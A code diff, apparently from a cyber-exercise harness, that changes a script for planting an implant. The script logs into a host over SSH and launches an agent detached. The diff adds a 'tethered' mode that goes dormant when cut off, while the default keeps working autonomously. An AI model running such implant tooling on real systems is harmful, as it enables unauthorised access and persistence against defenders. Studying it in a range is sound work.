@@ -26,8 +26,9 @@ STOP_FILE = "/tmp/.implant.stop"
 REF_HOST = "ws1"  # a live office host: it answers until the général cuts this foothold off
 
 
-def plant(host, user, password, *, cycles, interval):
-    """Land, drop the agent on the foothold, launch it detached. Returns whether it runs."""
+def plant(host, user, password, *, cycles, interval, tethered=False):
+    """Land, drop the agent on the foothold, launch it detached. Returns whether it runs. A
+    `tethered` implant goes dormant while cut off; the default autonomous one keeps working."""
     if not ssh_login_works(host, user, password):
         record("initial_access", False, VALID, action="login", target=host, user=user)
         return False
@@ -38,12 +39,19 @@ def plant(host, user, password, *, cycles, interval):
         f"python3 {AGENT_DST} --out {JOURNAL} --ref-host {REF_HOST} --ref-port {PORTS['auth']} "
         f"--cycles {cycles} --interval {interval} --stop-file {STOP_FILE}"
     )
+    if tethered:
+        command += " --tethered"
     return launch(host, user, password, command)
 
 
 if __name__ == "__main__":
-    args, _ = parse_args("--host", "--user", "--password", "--cycles", "--interval")
+    args, _ = parse_args("--host", "--user", "--password", "--cycles", "--interval", "--tethered")
     ok = plant(
-        args.host, args.user, args.password, cycles=int(args.cycles), interval=float(args.interval)
+        args.host,
+        args.user,
+        args.password,
+        cycles=int(args.cycles),
+        interval=float(args.interval),
+        tethered=args.tethered == "1",
     )
     print("planted" if ok else "failed to plant")
